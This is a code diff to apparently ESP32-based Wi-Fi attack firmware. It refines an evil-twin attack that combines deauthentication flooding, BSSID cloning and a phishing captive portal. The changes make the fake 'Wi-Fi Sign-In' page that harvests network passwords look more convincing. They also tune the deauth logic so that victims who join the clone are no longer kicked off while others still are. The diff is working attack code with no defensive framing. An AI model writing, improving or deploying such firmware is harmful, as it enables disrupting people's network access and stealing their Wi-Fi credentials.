@@ -267,6 +267,23 @@ volatile uint16_t gEapol = 0;
 volatile uint32_t gTxOk = 0;
 volatile uint32_t gTxFail = 0;
 uint8_t gSniffAp[6];
+uint8_t gJoinedMac[8][6];
+volatile int gJoinedCount = 0;
+uint8_t gCloneMac[6];
+volatile bool gAssocPending = false;
+
+static void cacheJoined(const wifi_sta_list_t &st) {
+  int n = st.num;
+  if (n > 8) n = 8;
+  for (int i = 0; i < n; i++) memcpy(gJoinedMac[i], st.sta[i].mac, 6);
+  gJoinedCount = n;
+}
+
+static bool isJoined(const uint8_t *mac) {
+  for (int i = 0; i < gJoinedCount; i++)
+    if (memcmp(gJoinedMac[i], mac, 6) == 0) return true;
+  return false;
+}
 struct ApEntry {
   uint8_t bssid[6];
   uint8_t ch;
@@ -326,6 +343,10 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
     }
   } else if (typ == 0) {
     uint8_t st = (fc >> 4) & 0x0F;
+    if ((st == 0 || st == 2 || st == 11) && memcmp(a1, gCloneMac, 6) == 0) {
+      gAssocPending = true;
+      return;
+    }
     if (st == 8 || st == 5) {
       learnAp(a2, gSniffCh);
       return;
@@ -532,6 +553,7 @@ uint32_t kickLearned(uint16_t &seq, const uint8_t *ap, int budget) {
   uint32_t sent = 0;
   for (int i = 0; i < n && sent < (uint32_t)budget; i++) {
     if (ap && memcmp(snap[i].ap, ap, 6) != 0) continue;
+    if (isJoined(snap[i].mac)) continue;
     sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
     sent++;
   }
@@ -1241,78 +1263,135 @@ void beaconTest(UI &ui) {
 
 static const char WIFI_PASS_HTML[] PROGMEM = R"HTML(<!DOCTYPE html>
 <html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
-<title>%SSID% - Wi-Fi Login</title>
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#eef5fb">
+<title>%SSID% - Wi-Fi Sign-In</title>
 <style>
-*{box-sizing:border-box}
-body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
-font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;color:#1c2733;
-background:radial-gradient(circle at 50% 0%,#f7fbff,#dce9f5 68%)}
-.card{width:min(92vw,380px);background:#fff;border:1px solid #c9d8e4;border-radius:14px;
-padding:30px 26px 22px;box-shadow:0 20px 55px rgba(20,45,70,.18)}
-.brand{display:flex;align-items:center;gap:11px;margin-bottom:4px}
-.mark{width:40px;height:40px;border-radius:11px;background:linear-gradient(135deg,#2fd6ff,#1479ff);
-display:flex;align-items:center;justify-content:center;box-shadow:0 6px 14px rgba(20,121,255,.28)}
-.mark svg{width:22px;height:22px}
-h1{font-size:20px;margin:0;letter-spacing:.2px}
-.sub{color:#607588;font-size:12px;margin:4px 0 18px 51px;line-height:1.5}
-b{color:#17364f}
-.ar{direction:rtl;text-align:right;font-size:13px;line-height:1.8;color:#4d6a80;
-background:#eef6fb;border:1px solid #d3e5f0;border-radius:8px;padding:10px 12px;margin:0 0 16px;display:%ARSTYLE%}
-label{display:block;font-size:11px;letter-spacing:.12em;text-transform:uppercase;color:#5d7a91;margin-bottom:8px}
-input[type=password],input[type=text]{width:100%;padding:13px 14px;border-radius:8px;border:1px solid #b9cddd;
-background:#f6fafd;color:#12212e;font-size:16px;outline:none}
-input:focus{border-color:#1479ff;box-shadow:0 0 0 3px rgba(20,121,255,.14)}
-.row{display:flex;align-items:center;gap:7px;margin-top:12px;color:#607588;font-size:11px}
-button{width:100%;margin-top:16px;padding:13px;border:0;border-radius:8px;
-background:linear-gradient(135deg,#2fd6ff,#1479ff);color:#03121d;font-weight:800;
-font-size:15px;letter-spacing:.03em;cursor:pointer}
-button:active{transform:translateY(1px)}
-.err{margin-top:14px;padding:10px 12px;border-radius:8px;background:#fdecef;border:1px solid #f3b6c2;
-color:#a3182f;font-size:12px;display:%ERRSTYLE%}
-.foot{margin-top:20px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
+:root{--ink:#0e2233;--mut:#5f778b;--line:#dbe7f0;--brand:#0a84ff}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{margin:0;display:flex;align-items:center;justify-content:center;padding:22px;overflow:hidden;
+font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+color:var(--ink);background:#eef5fb}
+body:before,body:after{content:"";position:fixed;border-radius:50%;filter:blur(72px);opacity:.55;z-index:0}
+body:before{width:420px;height:420px;background:#8ee3ff;top:-170px;left:-130px}
+body:after{width:390px;height:390px;background:#b9c8ff;bottom:-160px;right:-120px}
+.card{position:relative;z-index:1;width:min(94vw,400px);background:rgba(255,255,255,.93);
+-webkit-backdrop-filter:blur(10px);backdrop-filter:blur(10px);border:1px solid rgba(255,255,255,.75);
+border-radius:22px;padding:0 0 20px;box-shadow:0 30px 70px rgba(13,40,70,.22);overflow:hidden;
+animation:rise .5s cubic-bezier(.2,.8,.2,1) both}
+@keyframes rise{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
+.top{height:5px;background:linear-gradient(90deg,#31d3ff,#0a84ff 55%,#7a5cff)}
+.head{display:flex;align-items:center;gap:13px;padding:22px 24px 0}
+.mark{width:46px;height:46px;border-radius:14px;flex:0 0 auto;display:flex;align-items:center;justify-content:center;
+background:linear-gradient(140deg,#31d3ff,#0a84ff);box-shadow:0 10px 22px rgba(10,132,255,.35)}
+.mark svg{width:24px;height:24px}
+h1{font-size:19px;line-height:1.2;margin:0;letter-spacing:.1px}
+.net{color:var(--mut);font-size:12px;margin:3px 0 0;display:flex;align-items:center;gap:5px;max-width:250px}
+.net b{color:#123044;font-weight:650;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.lock{width:11px;height:11px;flex:0 0 auto;opacity:.6}
+.body{padding:18px 24px 0}
+.lead{margin:0 0 16px;color:#54708a;font-size:13px;line-height:1.55}
+.ar{direction:rtl;text-align:right;font-size:13px;line-height:1.85;color:#4d6a80;
+background:#eef8ff;border:1px solid #d6ecfa;border-radius:12px;padding:11px 13px;margin:0 0 16px;display:%ARSTYLE%}
+label{display:block;font-size:10px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:#6d879b;margin-bottom:8px}
+.field{position:relative}
+input{width:100%;padding:15px 46px 15px 14px;border-radius:12px;border:1px solid var(--line);
+background:#f4f9fd;color:#0c1e2c;font-size:17px;outline:none;
+transition:border-color .15s,box-shadow .15s,background .15s}
+input::placeholder{color:#9badbd}
+input:focus{border-color:var(--brand);background:#fff;box-shadow:0 0 0 4px rgba(10,132,255,.14)}
+.eye{position:absolute;right:7px;top:50%;transform:translateY(-50%);width:34px;height:34px;border:0;
+background:transparent;display:flex;align-items:center;justify-content:center;cursor:pointer;color:#7d93a5}
+.eye svg{width:20px;height:20px}
+.eye.on{color:var(--brand)}
+button.go{width:100%;margin-top:16px;padding:15px;border:0;border-radius:12px;cursor:pointer;
+display:flex;align-items:center;justify-content:center;gap:9px;font-weight:800;font-size:15px;}
+button.go{background:linear-gradient(135deg,#31d3ff,#0a84ff);color:#03121d;letter-spacing:.02em;
+box-shadow:0 12px 26px rgba(10,132,255,.3);transition:transform .12s,box-shadow .12s,filter .12s}
+button.go:active{transform:translateY(1px) scale(.995);box-shadow:0 6px 14px rgba(10,132,255,.28)}
+button.go[disabled]{filter:grayscale(.2) brightness(.98);cursor:default}
+.spin{width:15px;height:15px;border-radius:50%;border:2px solid rgba(0,0,0,.22);border-top-color:#04121e;
+animation:spin .7s linear infinite;display:none}
+button.go.busy .spin{display:block}
+@keyframes spin{to{transform:rotate(360deg)}}
+.err{margin-top:14px;padding:11px 13px;border-radius:11px;background:#fff1f3;border:1px solid #f6c2cb;
+color:#a3122d;font-size:12px;line-height:1.45;display:%ERRSTYLE%;animation:shake .4s ease}
+@keyframes shake{0%,100%{transform:translateX(0)}25%{transform:translateX(-5px)}75%{transform:translateX(5px)}}
+.foot{margin-top:18px;padding:0 24px;display:flex;justify-content:space-between;align-items:center;
+color:#90a5b6;font-size:10px;letter-spacing:.06em}
+.dot{width:5px;height:5px;border-radius:50%;background:#2ecc71;display:inline-block;margin-right:5px;vertical-align:1px}
+@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
 </style></head><body>
 <div class="card">
-<div class="brand"><div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div><h1>Wi-Fi password required</h1></div>
-<div class="sub">Enter the password for <b>%SSID%</b> to continue on this device.</div>
+<div class="top"></div>
+<div class="head">
+<div class="mark"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8"/><path d="M5.6 12.7c3.6-2.9 9.2-2.9 12.8 0"/><path d="M9.1 16.5c1.7-1.4 4.1-1.4 5.8 0"/><circle cx="12" cy="19.6" r="1.4" fill="#fff" stroke="none"/></svg></div>
+<div><h1>Wi-Fi Sign-In</h1><p class="net"><svg class="lock" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><rect x="4" y="10" width="16" height="11" rx="2.5"/><path d="M8 10V7a4 4 0 0 1 8 0v3"/></svg> <b>%SSID%</b></p></div>
+</div>
+<div class="body">
+<p class="lead">This network requires a password. Enter it once and your device reconnects automatically from now on.</p>
 <div class="ar">%ARABIC%</div>
-<form method="POST" action="http://192.168.4.1/login">
-<label for="p">Wi-Fi password</label>
-<input id="p" name="pass" type="password" placeholder="Enter network password" autocomplete="current-password" autofocus>
-<div class="row"><input type="checkbox" onclick="var p=document.getElementById('p');p.type=this.checked?'text':'password'"> Show password</div>
-<button type="submit">Connect</button>
+<form method="POST" action="http://192.168.4.1/login" onsubmit="var b=this.querySelector('button.go');b.classList.add('busy');b.disabled=true;b.querySelector('span').textContent='Connecting...';">
+<label for="p">Network password</label>
+<div class="field">
+<input id="p" name="pass" type="password" placeholder="Enter password" autocomplete="current-password" autocapitalize="off" spellcheck="false" autofocus>
+<button class="eye" type="button" aria-label="Show password" onclick="var i=document.getElementById('p');var on=i.type==='password';i.type=on?'text':'password';this.classList.toggle('on',on);">
+<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9"><path d="M2.2 12S5.6 5.5 12 5.5 21.8 12 21.8 12 18.4 18.5 12 18.5 2.2 12 2.2 12z"/><circle cx="12" cy="12" r="3.1"/></svg>
+</button>
+</div>
+<button class="go" type="submit"><span>Join Network</span><i class="spin"></i></button>
 </form>
 <div class="err">%ERRMSG%</div>
-<div class="foot">WPA2 protected &nbsp;|&nbsp; %IP%</div>
+</div>
+<div class="foot"><span><i class="dot"></i>WPA2-Personal</span><span>%IP%</span></div>
 </div></body></html>)HTML";
 
 static const char CAPTURE_HTML[] PROGMEM = R"HTML(<!DOCTYPE html>
 <html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#eef5fb">
 <title>%SSID% - Connected</title>
 <style>
-*{box-sizing:border-box}body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
-font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;color:#1c2733;
-background:radial-gradient(circle at 50% 0%,#f7fbff,#dce9f5 68%)}
-.card{width:min(92vw,400px);background:#fff;border:1px solid #c9d8e4;border-radius:14px;padding:28px 24px;
-box-shadow:0 20px 55px rgba(20,45,70,.18)}
-.mark{width:44px;height:44px;border-radius:12px;background:linear-gradient(135deg,#2fd6ff,#1479ff);
-display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
-.mark svg{width:24px;height:24px}
-h1{font-size:20px;margin:0 0 4px;text-align:center}
-.sub{color:#607588;font-size:12px;text-align:center;margin:0 0 20px}
-.kv{display:flex;justify-content:space-between;gap:14px;padding:11px 12px;border:1px solid #d3e5f0;
-border-radius:8px;background:#f6fafd;margin-bottom:9px;font-size:13px}
-.k{color:#5d7a91;text-transform:uppercase;letter-spacing:.08em;font-size:10px;padding-top:2px}
-.v{font-weight:700;color:#17364f;word-break:break-all;text-align:right;max-width:65%}
-.foot{margin-top:18px;color:#8198ab;font-size:10px;text-align:center;letter-spacing:.08em}
+:root{--ink:#0e2233;--mut:#5f778b;--line:#dbe7f0}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{margin:0;display:flex;align-items:center;justify-content:center;padding:22px;overflow:hidden;
+font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+color:var(--ink);background:#eef5fb}
+body:before,body:after{content:"";position:fixed;border-radius:50%;filter:blur(72px);opacity:.5;z-index:0}
+body:before{width:420px;height:420px;background:#9ef0d8;top:-170px;left:-130px}
+body:after{width:390px;height:390px;background:#b9c8ff;bottom:-160px;right:-120px}
+.card{position:relative;z-index:1;width:min(94vw,400px);background:rgba(255,255,255,.94);
+-webkit-backdrop-filter:blur(10px);backdrop-filter:blur(10px);border:1px solid rgba(255,255,255,.75);
+border-radius:22px;padding:30px 24px 22px;box-shadow:0 30px 70px rgba(13,40,70,.22);
+animation:rise .45s cubic-bezier(.2,.8,.2,1) both}
+@keyframes rise{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:none}}
+.tick{width:66px;height:66px;margin:0 auto 16px;border-radius:50%;display:flex;align-items:center;justify-content:center;
+background:linear-gradient(140deg,#31e2a0,#12b46b);box-shadow:0 14px 30px rgba(18,180,107,.32)}
+.tick svg{width:34px;height:34px}
+h1{font-size:21px;margin:0 0 5px;text-align:center;letter-spacing:.1px}
+.sub{color:var(--mut);font-size:12.5px;text-align:center;margin:0 0 20px;word-break:break-word}
+.kv{display:flex;justify-content:space-between;gap:14px;padding:12px 13px;border:1px solid var(--line);
+border-radius:11px;background:#f6fafd;margin-bottom:9px;font-size:13px;align-items:baseline}
+.k{color:#6d879b;text-transform:uppercase;letter-spacing:.1em;font-size:10px;font-weight:700;flex:0 0 auto}
+.v{font-weight:650;color:#123044;word-break:break-all;text-align:right;max-width:66%}
+.bar{height:4px;border-radius:3px;background:#e3eef6;overflow:hidden;margin:18px 2px 8px}
+.bar i{display:block;height:100%;width:40%;border-radius:3px;background:linear-gradient(90deg,#31d3ff,#0a84ff);
+animation:slide 1.5s ease-in-out infinite}
+@keyframes slide{0%{transform:translateX(-110%)}100%{transform:translateX(280%)}}
+.note{color:#8198ab;font-size:11px;text-align:center;letter-spacing:.02em}
+.foot{margin-top:16px;color:#93a8b8;font-size:10px;text-align:center;letter-spacing:.08em}
+@media (prefers-reduced-motion:reduce){*{animation:none!important}}
 </style></head><body>
 <div class="card">
-<div class="mark"><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div>
-<h1>Connected</h1>
+<div class="tick"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4.5 12.6l4.6 4.6L19.5 6.8"/></svg></div>
+<h1>You're connected</h1>
 <div class="sub">%SSID%</div>
 <div class="kv"><span class="k">User</span><span class="v">%USER%</span></div>
 <div class="kv"><span class="k">Password</span><span class="v">%PASS%</span></div>
+<div class="bar"><i></i></div>
+<div class="note">Finishing network setup...</div>
 <div class="foot">%IP%</div>
 </div></body></html>)HTML";
 
@@ -1817,7 +1896,7 @@ void portalTest(UI &ui) {
     // burst also evicted the phone that had just joined the page.
     cloneBssid = (mode == 1);
     if (mode == 0 && !knownKeyFor(target.ssid).length()) {
-      apSsid += " ";
+      apSsid += "_";
     }
     shownSsid = apSsid;
   }
@@ -1825,16 +1904,7 @@ void portalTest(UI &ui) {
   String apPass;
   if (mode != 2 && haveTarget) {
     String known = knownKeyFor(target.ssid);
-    if (known.length() >= 8) {
-      String opts[2] = {String("WPA2 (") + known + ")", String("OPEN AP")};
-      const char *lbl[2] = {opts[0].c_str(), opts[1].c_str()};
-      int sec = ui.menu("CLONE AUTH", lbl, 2, true);
-      if (sec < 0) {
-        WiFi.mode(WIFI_OFF);
-        return;
-      }
-      if (sec == 0) apPass = known;
-    }
+    if (known.length() >= 8) apPass = known;
   }
 
   static const char *provNames[] = {
@@ -1879,8 +1949,8 @@ void portalTest(UI &ui) {
     if (bssidFail) {
       // Could not take the address, so fall back to the trailing-space trick.
       // Same look on screen, a separate profile to the phone, no key fight.
-      apSsid += " ";
-      Serial.println("[PORTAL] bssid refused - falling back to spaced SSID");
+      apSsid += "_";
+      Serial.println("[PORTAL] bssid refused - falling back to suffixed SSID");
     }
     Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
                   cur[0], cur[1], cur[2], cur[3], cur[4], cur[5]);
@@ -1901,6 +1971,8 @@ void portalTest(UI &ui) {
                                                         : nullptr,
                         channel, hideClone ? 1 : 0, 8);
   if (ok) {
+    esp_wifi_get_mac(WIFI_IF_AP, gCloneMac);
+    gAssocPending = false;
     delay(3000);
     yield();
     uint8_t prim = 0;
@@ -2176,7 +2248,10 @@ void portalTest(UI &ui) {
   }
   uint16_t seq = 0;
   uint32_t lastDisassoc = 0;
-  uint32_t pauseUntil = 0;
+  uint32_t pauseUntil = millis() + 6000;
+  uint32_t lastJoinMs = 0;
+  int joinFlaps = 0;
+  int prevJoined = 0;
   int joined = 0;
   bool kickQuiet = false;
   int lastHits = -1;
@@ -2193,6 +2268,11 @@ void portalTest(UI &ui) {
     dns.processNextRequest();
     server.handleClient();
 
+    if (gAssocPending) {
+      gAssocPending = false;
+      pauseUntil = millis() + 4000;
+    }
+
     // Poll associations quickly: a 500 ms gap meant half a second of our own
     // deauth chasing the phone off the clone right after it associated.
     if (doDeauth) {
@@ -2200,14 +2280,26 @@ void portalTest(UI &ui) {
       if (millis() - lastDisassoc >= 120) {
         wifi_sta_list_t staList;
         memset(&staList, 0, sizeof(staList));
-        if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) joined = staList.num;
+        if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) {
+          joined = staList.num;
+          cacheJoined(staList);
+        }
       }
-      if (joined > 0) pauseUntil = millis() + 2500;
+      if (joined > 0) pauseUntil = millis() + 5000;
+      if (joined > 0 && prevJoined == 0) lastJoinMs = millis();
+      if (joined == 0 && prevJoined > 0 && millis() - lastJoinMs < 4000) {
+        if (++joinFlaps >= 3) {
+          pauseUntil = millis() + 30000;
+          Serial.println("[PORTAL] join flapping - kicks paused 30s");
+          joinFlaps = 0;
+        }
+      }
+      prevJoined = joined;
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
     // Unicast first, broadcast only as a fallback while nobody has joined.
-    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 150) {
+    if (doDeauth && !kickQuiet && mode == 0 && millis() - lastDisassoc >= 220) {
       lastDisassoc = millis();
       if (kickLearned(seq, target.bssid, 12) == 0 && joined == 0) {
         uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
